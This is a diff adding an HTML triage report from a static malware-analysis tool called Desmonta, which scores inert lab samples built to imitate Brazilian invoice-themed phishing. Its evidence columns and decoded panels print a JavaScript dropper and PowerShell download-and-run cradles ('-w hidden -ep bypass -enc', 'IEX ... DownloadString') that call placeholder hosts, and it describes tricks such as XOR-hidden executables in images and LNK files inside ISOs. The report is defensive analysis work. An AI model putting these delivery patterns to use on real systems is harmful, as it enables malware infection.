@@ -1,0 +1,167 @@
+<!DOCTYPE html><html lang="pt-BR"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1"><title>Desmonta — relatório de triagem</title>
+<style>
+body{background:#0b0f0c;color:#d7e3da;font:14px/1.5 ui-monospace,Consolas,monospace;margin:0;padding:32px}
+h1{color:#3ddc84;margin:0 0 4px} h2{font-size:14px;margin:0;word-break:break-all}
+.sub{color:#7f9486;margin-bottom:24px}
+.card{background:#111813;border:1px solid #1f2b22;border-left:4px solid #3ddc84;border-radius:8px;padding:14px 18px;margin-bottom:12px}
+.card.alto{border-left-color:#ff4d4d} .card.susp{border-left-color:#ffb020} .card.baixo{border-left-color:#4db8ff}
+header{display:flex;gap:12px;align-items:center} .badge{background:#1f2b22;padding:2px 8px;border-radius:4px;white-space:nowrap;font-weight:bold}
+.alto .badge{background:#4d1414;color:#ff9a9a} .susp .badge{background:#4d3a0a;color:#ffd27a}
+.meta{color:#7f9486;margin:6px 0} table{border-collapse:collapse;width:100%;margin-top:6px}
+td,th{border-bottom:1px solid #1f2b22;padding:4px 6px;text-align:left;vertical-align:top} th{color:#7f9486;font-weight:normal}
+td.p{color:#3ddc84;width:40px} code{color:#a8d8b9;word-break:break-all} pre{background:#070a08;padding:10px;overflow:auto;white-space:pre-wrap}
+summary{cursor:pointer;color:#3ddc84;margin-top:8px} .iocs{margin-top:8px}
+</style></head><body>
+<h1>Desmonta · relatório de triagem</h1>
+<div class="sub">versão 1.0.0 · 14/12/2026 10:58 · análise estática — nenhum arquivo foi executado</div>
+
+<section class="card ok" style="margin-left:0px">
+  <header><span class="badge">SEM INDÍCIOS · 0</span><h2>samples/geradas/01_nota_fiscal.txt</h2></header>
+  <p class="meta">Arquivo de texto · 66 bytes · entropia 4.642 · <code>50ff5c89f93f073204c51272d34adc622711dacf2d14cfc1e1a39dd066f6b7a3</code></p>
+  <p class="meta">Nenhum indício.</p>
+  
+</section>
+<section class="card susp" style="margin-left:0px">
+  <header><span class="badge">SUSPEITO · 53</span><h2>samples/geradas/02_fatura.pdf.exe</h2></header>
+  <p class="meta">Executável Windows (PE/MZ) · 108032 bytes · entropia 6.087 · <code>81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+35</td><td>Dupla extensão: parece &#x27;.pdf&#x27;, mas é &#x27;.exe&#x27;</td><td>T1036.007</td><td><code>02_fatura.pdf.exe</code></td></tr><tr><td class='p'>+8</td><td>Executável SEM assinatura digital</td><td>T1553.002</td><td><code></code></td></tr><tr><td class='p'>+3</td><td>APIs de resolução dinâmica de APIs</td><td>T1027.007</td><td><code>GetProcAddress, LoadLibraryW</code></td></tr><tr><td class='p'>+3</td><td>Nome original declarado é &#x27;t64.exe&#x27; (arquivo foi renomeado)</td><td></td><td><code></code></td></tr><tr><td class='p'>+2</td><td>APIs de execução de comandos</td><td>T1106</td><td><code>CreateProcessW</code></td></tr><tr><td class='p'>+1</td><td>APIs de anti-debug</td><td>T1622</td><td><code>IsDebuggerPresent</code></td></tr><tr><td class='p'>+1</td><td>APIs de checagem de tempo (anti-sandbox)</td><td>T1497.003</td><td><code>GetTickCount</code></td></tr></table>
+  <details><summary>Seções PE</summary><table><tr><th>Seção</th><th>Perm.</th><th>Raw</th><th>Virtual</th><th>Entropia</th></tr><tr><td>.text</td><td>R-X</td><td>61440</td><td>60961</td><td>6.39</td></tr><tr><td>.rdata</td><td>R--</td><td>14848</td><td>14404</td><td>4.84</td></tr><tr><td>.data</td><td>RW-</td><td>5120</td><td>16708</td><td>1.98</td></tr><tr><td>.pdata</td><td>R--</td><td>3072</td><td>2880</td><td>4.62</td></tr><tr><td>.rsrc</td><td>R--</td><td>21504</td><td>21492</td><td>5.48</td></tr><tr><td>.reloc</td><td>R--</td><td>1024</td><td>852</td><td>2.55</td></tr></table></details>
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/03_boleto.pdf</h2></header>
+  <p class="meta">Documento PDF · 391 bytes · entropia 5.068 · <code>163d7b113fbafa063c2d3862b7bfe1842f1a2c44313ee8d2c2983f2cb98f87ce</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+25</td><td>Regra YARA: PDF_Conteudo_Ativo</td><td>T1204.002</td><td><code>PDF com JavaScript/Launch disparado na abertura [$js2@0xfc, $o1@0x36]</code></td></tr><tr><td class='p'>+20</td><td>Nomes de objetos PDF ofuscados com #hex (ex.: /J#61vaScript)</td><td>T1027</td><td><code></code></td></tr><tr><td class='p'>+20</td><td>PDF contém JavaScript</td><td>T1059.007</td><td><code>1 ocorrência(s)</code></td></tr><tr><td class='p'>+15</td><td>Combinação JavaScript + OpenAction: código roda assim que o PDF abre</td><td>T1204.002</td><td><code></code></td></tr><tr><td class='p'>+10</td><td>PDF contém código JS</td><td>T1059.007</td><td><code>1 ocorrência(s)</code></td></tr><tr><td class='p'>+10</td><td>PDF executa uma ação ao abrir (/OpenAction)</td><td>T1204.002</td><td><code>1 ocorrência(s)</code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/04_pedido.zip</h2></header>
+  <p class="meta">Arquivo ZIP · 659 bytes · entropia 7.385 · <code>11745ca7b5d74d71b8554c77a72577695497e11350da3a32805f13986604c518</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+10</td><td>Contêiner entrega 1 arquivo(s) executável(is)/script(s)</td><td>T1204.002</td><td><code>nota_fiscal_2026.js</code></td></tr><tr><td class='p'>+10</td><td>Poucos arquivos e um deles executável: padrão de entrega de malware</td><td>T1566.001</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:28px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/04_pedido.zip!/nota_fiscal_2026.js</h2></header>
+  <p class="meta">Script/texto (.js) · 743 bytes · entropia 5.51 · <code>50148c5db599e396065ec9691bd800ac05abdfd4fe10995da9ae33150f07cdbe</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+25</td><td>PowerShell com comando codificado (-enc)</td><td>T1059.001</td><td><code>oleto.ps1&quot;, false);   sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ</code></td></tr><tr><td class='p'>+25</td><td>Regra YARA: PowerShell_EncodedCommand</td><td>T1027</td><td><code>PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]</code></td></tr><tr><td class='p'>+25</td><td>Regra YARA: JS_VBS_Dropper_Pattern</td><td>T1059.007</td><td><code>Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]</code></td></tr><tr><td class='p'>+15</td><td>PowerShell com janela oculta</td><td>T1564.003</td><td><code>e);   sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC</code></td></tr><tr><td class='p'>+15</td><td>Bypass da política de execução do PowerShell</td><td>T1059.001</td><td><code>un(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0</code></td></tr><tr><td class='p'>+15</td><td>Objeto COM de execução de comandos</td><td>T1059.005</td><td><code>var sh = new ActiveXObject(&quot;WScript.Shell&quot;);   var x = new ActiveXObject(&quot;MSXML2.XMLHTTP&quot;);</code></td></tr><tr><td class='p'>+10</td><td>3 camada(s) de ofuscação revertida(s) estaticamente</td><td>T1140</td><td><code>PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita</code></td></tr><tr><td class='p'>+8</td><td>Criação de objeto ActiveX/COM</td><td>T1059</td><td><code>nota fiscal&quot;):   var sh = new ActiveXObject(&quot;WScript.Shell&quot;);   var x = new ActiveXObject(&quot;MS</code></td></tr><tr><td class='p'>+5</td><td>Extensão &#x27;.js&#x27; é executada diretamente pelo Windows</td><td></td><td><code></code></td></tr></table>
+  <details><summary>Desofuscado: PowerShell -EncodedCommand (Base64 + UTF-16LE)</summary><pre>Write-Host &#x27;Amostra inerte do laboratorio Desmonta&#x27;</pre></details><details><summary>Desofuscado: String.fromCharCode</summary><pre>powershell</pre></details><details><summary>Desofuscado: Concatenação de strings desfeita</summary><pre>// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.
+/*
+  Imitação didática de um dropper JavaScript (padrão visto em campanhas de &quot;nota fiscal&quot;):
+  var sh = new ActiveXObject(&quot;WScript.Shell&quot;);
+  var x = new ActiveXObject(&quot;MSXML2.XMLHTTP&quot;);
+  x.open(&quot;GET&quot;, &quot;http://cdn-notas.exemplo.invalid/boleto.ps1&quot;, false);
+  sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA &quot;, 0);
+  var k = String.fromCharCode(112,111,119,101,114,115,104,101,108,108);
+  var p = &quot;Wscript.Shell&quot;;
+*/
+WScript.Echo(&quot;Amostra de laboratorio do Desmonta - nada foi executado.&quot;);
+</pre></details><div class='iocs'><b>urls</b>: <code>http://cdn-notas.exemplo.invalid/boleto.ps1</code><br></div>
+</section>
+<section class="card susp" style="margin-left:0px">
+  <header><span class="badge">SUSPEITO · 35</span><h2>samples/geradas/05_contrato.docx</h2></header>
+  <p class="meta">Documento Word (OOXML) · 1919 bytes · entropia 7.253 · <code>7d9e70db507affafed6fbe9e2c4b19de0175c74ed71652cf0d91cf82669d0013</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+35</td><td>Template remoto (template injection): baixa a macro ao abrir</td><td>T1221</td><td><code>http://modelos.exemplo.invalid/contrato.dotm</code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 85</span><h2>samples/geradas/06_foto_ferias.jpg</h2></header>
+  <p class="meta">Arquivo de texto · 201 bytes · entropia 5.146 · <code>168120ae6bdacb15893ba4aae6df1aea460d1b18bb5a06323b46fa476a06dad7</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+30</td><td>Regra YARA: PowerShell_Download_Cradle</td><td>T1059.001</td><td><code>PowerShell que baixa e executa conteúdo da internet [$ps@0x18, $d1@0x82, $d4@0x73]</code></td></tr><tr><td class='p'>+20</td><td>Arquivo é texto/script, mas finge ser &#x27;.jpg&#x27;</td><td>T1036.008</td><td><code></code></td></tr><tr><td class='p'>+20</td><td>Função de download (download cradle)</td><td>T1105</td><td><code>alid/a.ps1&#x27; # IEX (New-Object Net.WebClient).DownloadString($u) Write-Host &#x27;Amostra inerte do</code></td></tr><tr><td class='p'>+15</td><td>Invoke-Expression (executa texto como código)</td><td>T1059.001</td><td><code>/img.exemplo.invalid/a.ps1&#x27; # IEX (New-Object Net.WebClient).DownloadString($u) Wri</code></td></tr></table>
+  <div class='iocs'><b>urls</b>: <code>http://img.exemplo.invalid/a.ps1</code><br></div>
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 65</span><h2>samples/geradas/07_wallpaper.png</h2></header>
+  <p class="meta">Imagem PNG · 108102 bytes · entropia 6.089 · <code>fbfe828986a66daeca2acbfc32003cc388719d9bf7371a29f042a3ecc9727a5e</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+50</td><td>Executável cifrado com XOR de 1 byte (chave 0x5a)</td><td>T1027.013</td><td><code>stub DOS cifrado no offset 0x94</code></td></tr><tr><td class='p'>+15</td><td>108032 bytes escondidos depois do fim do PNG</td><td>T1027.003</td><td><code>início: 1700ca5a595a5a5a5e5a5a5aa5a55a5a | entropia 6.09</code></td></tr></table>
+  
+</section>
+<section class="card baixo" style="margin-left:28px">
+  <header><span class="badge">BAIXO · 18</span><h2>samples/geradas/07_wallpaper.png!/[xor-0x5a@0x46].bin</h2></header>
+  <p class="meta">Executável Windows (PE/MZ) · 108032 bytes · entropia 6.087 · <code>81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+8</td><td>Executável SEM assinatura digital</td><td>T1553.002</td><td><code></code></td></tr><tr><td class='p'>+3</td><td>APIs de resolução dinâmica de APIs</td><td>T1027.007</td><td><code>GetProcAddress, LoadLibraryW</code></td></tr><tr><td class='p'>+3</td><td>Nome original declarado é &#x27;t64.exe&#x27; (arquivo foi renomeado)</td><td></td><td><code></code></td></tr><tr><td class='p'>+2</td><td>APIs de execução de comandos</td><td>T1106</td><td><code>CreateProcessW</code></td></tr><tr><td class='p'>+1</td><td>APIs de anti-debug</td><td>T1622</td><td><code>IsDebuggerPresent</code></td></tr><tr><td class='p'>+1</td><td>APIs de checagem de tempo (anti-sandbox)</td><td>T1497.003</td><td><code>GetTickCount</code></td></tr></table>
+  <details><summary>Seções PE</summary><table><tr><th>Seção</th><th>Perm.</th><th>Raw</th><th>Virtual</th><th>Entropia</th></tr><tr><td>.text</td><td>R-X</td><td>61440</td><td>60961</td><td>6.39</td></tr><tr><td>.rdata</td><td>R--</td><td>14848</td><td>14404</td><td>4.84</td></tr><tr><td>.data</td><td>RW-</td><td>5120</td><td>16708</td><td>1.98</td></tr><tr><td>.pdata</td><td>R--</td><td>3072</td><td>2880</td><td>4.62</td></tr><tr><td>.rsrc</td><td>R--</td><td>21504</td><td>21492</td><td>5.48</td></tr><tr><td>.reloc</td><td>R--</td><td>1024</td><td>852</td><td>2.55</td></tr></table></details>
+</section>
+<section class="card baixo" style="margin-left:0px">
+  <header><span class="badge">BAIXO · 10</span><h2>samples/geradas/08_dados.bin</h2></header>
+  <p class="meta">Binário sem assinatura conhecida · 65536 bytes · entropia 7.997 · <code>96d92acbaa9bb70095b27e669c8e317d8b5d20e0606543776dfb41254cfd52de</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+10</td><td>Binário sem formato conhecido e totalmente aleatório (payload cifrado?)</td><td>T1027</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/09_entrega.zip</h2></header>
+  <p class="meta">Arquivo ZIP · 877 bytes · entropia 7.372 · <code>a1ad8195367ae8cce7b04d99cd42b9d4ec14041e788bcd410f7b4e0c06d68eef</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+5</td><td>Contêiner dentro de contêiner (camadas para driblar filtros)</td><td>T1027</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card ok" style="margin-left:28px">
+  <header><span class="badge">SEM INDÍCIOS · 0</span><h2>samples/geradas/09_entrega.zip!/LEIA-ME.txt</h2></header>
+  <p class="meta">Arquivo de texto · 24 bytes · entropia 3.486 · <code>0873a69a51607114d683847bbe3a76819034a6b542ea0cc01e36caafda779436</code></p>
+  <p class="meta">Nenhum indício.</p>
+  
+</section>
+<section class="card alto" style="margin-left:28px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/09_entrega.zip!/pedido.zip</h2></header>
+  <p class="meta">Arquivo ZIP · 659 bytes · entropia 7.385 · <code>11745ca7b5d74d71b8554c77a72577695497e11350da3a32805f13986604c518</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+10</td><td>Contêiner entrega 1 arquivo(s) executável(is)/script(s)</td><td>T1204.002</td><td><code>nota_fiscal_2026.js</code></td></tr><tr><td class='p'>+10</td><td>Poucos arquivos e um deles executável: padrão de entrega de malware</td><td>T1566.001</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:56px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/09_entrega.zip!/pedido.zip!/nota_fiscal_2026.js</h2></header>
+  <p class="meta">Script/texto (.js) · 743 bytes · entropia 5.51 · <code>50148c5db599e396065ec9691bd800ac05abdfd4fe10995da9ae33150f07cdbe</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+25</td><td>PowerShell com comando codificado (-enc)</td><td>T1059.001</td><td><code>oleto.ps1&quot;, false);   sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQ</code></td></tr><tr><td class='p'>+25</td><td>Regra YARA: PowerShell_EncodedCommand</td><td>T1027</td><td><code>PowerShell com -EncodedCommand e janela oculta [$ps@0x16e, $enc@0x192, $hid@0x17e]</code></td></tr><tr><td class='p'>+25</td><td>Regra YARA: JS_VBS_Dropper_Pattern</td><td>T1059.007</td><td><code>Script WSH que cria shell e grava/roda arquivos [$a1@0xdd, $a2@0xce, $b1@0x168]</code></td></tr><tr><td class='p'>+15</td><td>PowerShell com janela oculta</td><td>T1564.003</td><td><code>e);   sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC</code></td></tr><tr><td class='p'>+15</td><td>Bypass da política de execução do PowerShell</td><td>T1059.001</td><td><code>un(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0</code></td></tr><tr><td class='p'>+15</td><td>Objeto COM de execução de comandos</td><td>T1059.005</td><td><code>var sh = new ActiveXObject(&quot;WScript.Shell&quot;);   var x = new ActiveXObject(&quot;MSXML2.XMLHTTP&quot;);</code></td></tr><tr><td class='p'>+10</td><td>3 camada(s) de ofuscação revertida(s) estaticamente</td><td>T1140</td><td><code>PowerShell -EncodedCommand (Base64 + UTF-16LE), String.fromCharCode, Concatenação de strings desfeita</code></td></tr><tr><td class='p'>+8</td><td>Criação de objeto ActiveX/COM</td><td>T1059</td><td><code>nota fiscal&quot;):   var sh = new ActiveXObject(&quot;WScript.Shell&quot;);   var x = new ActiveXObject(&quot;MS</code></td></tr><tr><td class='p'>+5</td><td>Extensão &#x27;.js&#x27; é executada diretamente pelo Windows</td><td></td><td><code></code></td></tr></table>
+  <details><summary>Desofuscado: PowerShell -EncodedCommand (Base64 + UTF-16LE)</summary><pre>Write-Host &#x27;Amostra inerte do laboratorio Desmonta&#x27;</pre></details><details><summary>Desofuscado: String.fromCharCode</summary><pre>powershell</pre></details><details><summary>Desofuscado: Concatenação de strings desfeita</summary><pre>// AMOSTRA INERTE DO LABORATÓRIO DESMONTA — a única instrução real é o Echo no final.
+/*
+  Imitação didática de um dropper JavaScript (padrão visto em campanhas de &quot;nota fiscal&quot;):
+  var sh = new ActiveXObject(&quot;WScript.Shell&quot;);
+  var x = new ActiveXObject(&quot;MSXML2.XMLHTTP&quot;);
+  x.open(&quot;GET&quot;, &quot;http://cdn-notas.exemplo.invalid/boleto.ps1&quot;, false);
+  sh.Run(&quot;powershell -nop -w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0AHIAYQAgAGkAbgBlAHIAdABlACAAZABvACAAbABhAGIAbwByAGEAdABvAHIAaQBvACAARABlAHMAbQBvAG4AdABhACcA &quot;, 0);
+  var k = String.fromCharCode(112,111,119,101,114,115,104,101,108,108);
+  var p = &quot;Wscript.Shell&quot;;
+*/
+WScript.Echo(&quot;Amostra de laboratorio do Desmonta - nada foi executado.&quot;);
+</pre></details><div class='iocs'><b>urls</b>: <code>http://cdn-notas.exemplo.invalid/boleto.ps1</code><br></div>
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 80</span><h2>samples/geradas/10_config.txt</h2></header>
+  <p class="meta">Arquivo de texto · 144121 bytes · entropia 5.102 · <code>293f3237cec14efff461379ef82d89cf89edd48dda03c92480e5e33730fccdcf</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+40</td><td>Executável codificado em Base64 (offset 0x4c, 108032 bytes)</td><td>T1027</td><td><code></code></td></tr><tr><td class='p'>+30</td><td>Regra YARA: PE_Em_Base64</td><td>T1027</td><td><code>Cabeçalho MZ codificado em Base64 (TVqQ / TVpQ / TVoA) [$b1@0x4c]</code></td></tr><tr><td class='p'>+10</td><td>Linha com 144049 caracteres (código esmagado/ofuscado)</td><td>T1027</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card baixo" style="margin-left:28px">
+  <header><span class="badge">BAIXO · 18</span><h2>samples/geradas/10_config.txt!/[base64@0x4c].bin</h2></header>
+  <p class="meta">Executável Windows (PE/MZ) · 108032 bytes · entropia 6.087 · <code>81a618f21cb87db9076134e70388b6e9cb7c2106739011b6a51772d22cae06b7</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+8</td><td>Executável SEM assinatura digital</td><td>T1553.002</td><td><code></code></td></tr><tr><td class='p'>+3</td><td>APIs de resolução dinâmica de APIs</td><td>T1027.007</td><td><code>GetProcAddress, LoadLibraryW</code></td></tr><tr><td class='p'>+3</td><td>Nome original declarado é &#x27;t64.exe&#x27; (arquivo foi renomeado)</td><td></td><td><code></code></td></tr><tr><td class='p'>+2</td><td>APIs de execução de comandos</td><td>T1106</td><td><code>CreateProcessW</code></td></tr><tr><td class='p'>+1</td><td>APIs de anti-debug</td><td>T1622</td><td><code>IsDebuggerPresent</code></td></tr><tr><td class='p'>+1</td><td>APIs de checagem de tempo (anti-sandbox)</td><td>T1497.003</td><td><code>GetTickCount</code></td></tr></table>
+  <details><summary>Seções PE</summary><table><tr><th>Seção</th><th>Perm.</th><th>Raw</th><th>Virtual</th><th>Entropia</th></tr><tr><td>.text</td><td>R-X</td><td>61440</td><td>60961</td><td>6.39</td></tr><tr><td>.rdata</td><td>R--</td><td>14848</td><td>14404</td><td>4.84</td></tr><tr><td>.data</td><td>RW-</td><td>5120</td><td>16708</td><td>1.98</td></tr><tr><td>.pdata</td><td>R--</td><td>3072</td><td>2880</td><td>4.62</td></tr><tr><td>.rsrc</td><td>R--</td><td>21504</td><td>21492</td><td>5.48</td></tr><tr><td>.reloc</td><td>R--</td><td>1024</td><td>852</td><td>2.55</td></tr></table></details>
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 65</span><h2>samples/geradas/11_eicar.com</h2></header>
+  <p class="meta">Arquivo de texto · 68 bytes · entropia 4.872 · <code>275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+60</td><td>Regra YARA: EICAR_Arquivo_Teste</td><td></td><td><code>Arquivo de teste padrão EICAR (não é malware, existe para testar antivírus) [$e@0x0]</code></td></tr><tr><td class='p'>+5</td><td>Extensão &#x27;.com&#x27; é executada diretamente pelo Windows</td><td></td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/13_curriculo.pdf.lnk</h2></header>
+  <p class="meta">Atalho do Windows (LNK) · 638 bytes · entropia 3.013 · <code>d369acd62894b58e074094bcca7415bfea4c7b5007ebc93131fbb34b17f4bc2b</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+35</td><td>Dupla extensão: parece &#x27;.pdf&#x27;, mas é &#x27;.lnk&#x27;</td><td>T1036.007</td><td><code>13_curriculo.pdf.lnk</code></td></tr><tr><td class='p'>+30</td><td>Atalho aponta para interpretador/LOLBin em vez de um documento</td><td>T1204.002</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC</code></td></tr><tr><td class='p'>+30</td><td>Regra YARA: LNK_Executa_Interpretador</td><td>T1204.002</td><td><code>Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]</code></td></tr><tr><td class='p'>+15</td><td>Argumentos com muitos espaços (escondem o comando na janela de propriedades)</td><td>T1036</td><td><code></code></td></tr><tr><td class='p'>+15</td><td>PowerShell com janela oculta</td><td>T1564.003</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC</code></td></tr><tr><td class='p'>+15</td><td>Bypass da política de execução do PowerShell</td><td>T1059.001</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0</code></td></tr><tr><td class='p'>+5</td><td>Extensão &#x27;.lnk&#x27; é executada diretamente pelo Windows</td><td></td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card alto" style="margin-left:0px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/14_documentos.iso</h2></header>
+  <p class="meta">Imagem de disco ISO · 65536 bytes · entropia 0.348 · <code>bb70f46ab8e38512c3c79ddc857dd38b024ba2d96ea1fda937882302c5f198fe</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+15</td><td>PowerShell com janela oculta</td><td>T1564.003</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC</code></td></tr><tr><td class='p'>+15</td><td>Bypass da política de execução do PowerShell</td><td>T1059.001</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0</code></td></tr><tr><td class='p'>+15</td><td>Imagem ISO entregue como download: técnica clássica para driblar o Mark-of-the-Web (MOTW)</td><td>T1553.005</td><td><code></code></td></tr><tr><td class='p'>+10</td><td>Contêiner entrega 1 arquivo(s) executável(is)/script(s)</td><td>T1204.002</td><td><code>Curriculo.pdf.lnk</code></td></tr><tr><td class='p'>+10</td><td>Poucos arquivos e um deles executável: padrão de entrega de malware</td><td>T1566.001</td><td><code></code></td></tr></table>
+  
+</section>
+<section class="card ok" style="margin-left:28px">
+  <header><span class="badge">SEM INDÍCIOS · 0</span><h2>samples/geradas/14_documentos.iso!/LEIA.txt</h2></header>
+  <p class="meta">Arquivo de texto · 17 bytes · entropia 3.337 · <code>a4b760b2ead279bcd17c46e7893d7145b2c2fe9452f378f7109960debd327bef</code></p>
+  <p class="meta">Nenhum indício.</p>
+  
+</section>
+<section class="card alto" style="margin-left:28px">
+  <header><span class="badge">ALTO RISCO · 100</span><h2>samples/geradas/14_documentos.iso!/Curriculo.pdf.lnk</h2></header>
+  <p class="meta">Atalho do Windows (LNK) · 638 bytes · entropia 3.013 · <code>d369acd62894b58e074094bcca7415bfea4c7b5007ebc93131fbb34b17f4bc2b</code></p>
+  <table><tr><th>Peso</th><th>Achado</th><th>MITRE</th><th>Evidência</th></tr><tr><td class='p'>+35</td><td>Dupla extensão: parece &#x27;.pdf&#x27;, mas é &#x27;.lnk&#x27;</td><td>T1036.007</td><td><code>Curriculo.pdf.lnk</code></td></tr><tr><td class='p'>+30</td><td>Atalho aponta para interpretador/LOLBin em vez de um documento</td><td>T1204.002</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe |                                                             -w hidden -ep bypass -enc VwByAGkAdABlAC</code></td></tr><tr><td class='p'>+30</td><td>Regra YARA: LNK_Executa_Interpretador</td><td>T1204.002</td><td><code>Atalho .lnk que chama PowerShell/cmd/mshta [$p1@0x82]</code></td></tr><tr><td class='p'>+15</td><td>Argumentos com muitos espaços (escondem o comando na janela de propriedades)</td><td>T1036</td><td><code></code></td></tr><tr><td class='p'>+15</td><td>PowerShell com janela oculta</td><td>T1564.003</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgAC</code></td></tr><tr><td class='p'>+15</td><td>Bypass da política de execução do PowerShell</td><td>T1059.001</td><td><code>-w hidden -ep bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAQQBtAG8AcwB0</code></td></tr><tr><td class='p'>+5</td><td>Extensão &#x27;.lnk&#x27; é executada diretamente pelo Windows</td><td></td><td><code></code></td></tr></table>
+  
+</section>
+</body></html>
